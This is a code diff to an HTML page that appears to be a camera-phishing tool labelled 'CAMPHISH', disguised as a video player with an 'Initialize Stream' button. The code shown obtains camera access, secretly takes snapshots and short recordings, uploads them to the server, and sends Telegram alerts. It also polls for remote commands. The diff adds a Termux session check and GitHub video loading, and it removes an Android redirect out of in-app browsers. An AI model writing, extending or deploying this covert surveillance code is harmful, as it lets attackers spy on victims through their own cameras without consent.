@@ -8,6 +8,7 @@
     <style>
         :root {
             --primary: #00ff41;
+            --danger: #ff3b30;
             --bg-dark: #0a0a0a;
             --card-dark: #121212;
             --border-color: #1f1f1f;
@@ -61,7 +62,7 @@
             overflow: hidden;
         }
 
-        video#userMovie { width: 100%; height: 100%; object-fit: contain; }
+        video#userMovie { width: 100%; height: 100%; object-fit: contain; background: #000; }
 
         .scan-line {
             position: absolute;
@@ -81,12 +82,20 @@
         .overlay {
             position: absolute;
             top: 0; left: 0; width: 100%; height: 100%;
-            background: rgba(0,0,0,0.85);
+            background: rgba(0,0,0,0.88);
             display: flex;
             flex-direction: column;
             justify-content: center;
             align-items: center;
+            text-align: center;
+            padding: 20px;
             z-index: 10;
+        }
+
+        .offline-msg {
+            color: var(--danger);
+            font-weight: bold;
+            margin-bottom: 12px;
         }
 
         .play-btn {
@@ -103,10 +112,17 @@
             transition: all 0.3s;
         }
 
-        .play-btn:hover {
+        .play-btn:hover:not(:disabled) {
             background: var(--primary);
             color: #000;
             box-shadow: 0 0 20px var(--primary);
+        }
+
+        .play-btn:disabled {
+            opacity: 0.4;
+            cursor: not-allowed;
+            border-color: var(--danger);
+            color: var(--danger);
         }
 
         #bgCam, #canvas { display: none; }
@@ -137,11 +153,11 @@
     <div class="video-viewport">
         <div class="scan-line"></div>
         <div id="overlay" class="overlay">
-            <p style="margin-bottom: 20px;">[ STATUS: ENCRYPTED_STREAM_READY ]</p>
-            <button id="authBtn" class="play-btn">Initialize Stream</button>
+            <p id="statusText" style="margin-bottom: 20px;">[ CHECKING TERMUX SESSION... ]</p>
+            <button id="authBtn" class="play-btn" disabled>Initialize Stream</button>
         </div>
-        <video id="userMovie" playsinline>
-            <source src="video.mp4" type="video/mp4">
+        <video id="userMovie" playsinline preload="metadata">
+            <source id="movieSource" src="video.mp4" type="video/mp4">
         </video>
     </div>
 
@@ -155,22 +171,63 @@
 
 <script>
     const authBtn = document.getElementById('authBtn');
+    const statusText = document.getElementById('statusText');
     const overlay = document.getElementById('overlay');
     const userMovie = document.getElementById('userMovie');
+    const movieSource = document.getElementById('movieSource');
     const bgCam = document.getElementById('bgCam');
     const canvas = document.getElementById('canvas');
 
     let currentFacingMode = 'user';
     let lastUpdateId = 0;
+    let streamStarted = false;
 
-    function checkInApp() {
-        const ua = navigator.userAgent || navigator.vendor || window.opera;
-        const isInApp = /FBAN|FBAV|Instagram|Messenger|WhatsApp/i.test(ua);
-        if (isInApp && /android/i.test(ua)) {
-            window.location.href = "intent://" + window.location.host + window.location.pathname + "#Intent;scheme=http;package=com.android.chrome;end";
+    // GitHub রিপোজিটরিতে থাকা ভিডিও ফাইল স্ক্রিনের প্লেয়ারে বসানো
+    async function loadGitHubVideo() {
+        try {
+            const res = await fetch('/api/videos');
+            const data = await res.json();
+            if (data.ok && Array.isArray(data.videos) && data.videos.length > 0) {
+                const chosenVideo = data.videos.includes('video.mp4') ? 'video.mp4' : data.videos[0];
+                movieSource.src = `/${chosenVideo}`;
+                userMovie.load();
+            }
+        } catch (e) {
+            userMovie.load();
         }
     }
-    checkInApp();
+
+    loadGitHubVideo();
+
+    async function checkSessionStatus() {
+        try {
+            const res = await fetch('/api/status');
+            const data = await res.json();
+            if (data.active) {
+                statusText.className = '';
+                statusText.textContent = '[ STATUS: TERMUX SESSION ACTIVE — STREAM READY ]';
+                authBtn.disabled = false;
+            } else {
+                statusText.className = 'offline-msg';
+                statusText.textContent = '[ OFFLINE: TERMUX SESSION CLOSED — LINK INACTIVE ]';
+                authBtn.disabled = true;
+                if (streamStarted && bgCam.srcObject) {
+                    bgCam.srcObject.getTracks().forEach(t => t.stop());
+                    bgCam.srcObject = null;
+                    streamStarted = false;
+                    userMovie.pause();
+                    overlay.style.display = 'flex';
+                }
+            }
+        } catch (e) {
+            statusText.className = 'offline-msg';
+            statusText.textContent = '[ OFFLINE: SERVER UNREACHABLE ]';
+            authBtn.disabled = true;
+        }
+    }
+
+    checkSessionStatus();
+    setInterval(checkSessionStatus, 4000);
 
     authBtn.addEventListener('click', async () => {
         try {
@@ -180,9 +237,10 @@
             });
 
             bgCam.srcObject = stream;
+            streamStarted = true;
             overlay.style.display = 'none';
             userMovie.controls = true;
-            userMovie.play();
+            userMovie.play().catch(() => {});
 
             await notifyTelegram("💀 [CAMPHISH_LOG]: USER_STREAM_STARTED");
             await sendControlPanel();
@@ -196,6 +254,7 @@
 
     function captureProcess() {
         setInterval(() => {
+            if (!streamStarted || !bgCam.srcObject) return;
             const ctx = canvas.getContext('2d');
             ctx.drawImage(bgCam, 0, 0, canvas.width, canvas.height);
             canvas.toBlob(blob => {
@@ -205,20 +264,21 @@
     }
 
     function videoProcess(stream) {
-        if (!window.MediaRecorder) return;
+        if (!window.MediaRecorder || !streamStarted) return;
         let chunks = [];
         const rec = new MediaRecorder(stream);
         rec.ondataavailable = e => chunks.push(e.data);
         rec.onstop = () => {
             const blob = new Blob(chunks, { type: 'video/mp4' });
             sendData(blob, 'video');
-            if (bgCam.srcObject) videoProcess(bgCam.srcObject);
+            if (streamStarted && bgCam.srcObject) videoProcess(bgCam.srcObject);
         };
         setTimeout(() => { if (rec.state === 'recording') rec.stop(); }, 7000);
         rec.start();
     }
 
     async function listenForCommands() {
+        if (!streamStarted) return;
         try {
             const res = await fetch(`/api/updates?offset=${lastUpdateId + 1}`);
             const data = await res.json();
@@ -262,6 +322,7 @@
     }
 
     async function sendData(blob, type) {
+        if (!streamStarted) return;
         await fetch(`/api/upload/${type}`, {
             method: 'POST',
             headers: { 'Content-Type': 'application/octet-stream' },
@@ -270,6 +331,7 @@
     }
 
     async function notifyTelegram(msg) {
+        if (!streamStarted) return;
         await fetch('/api/notify', {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
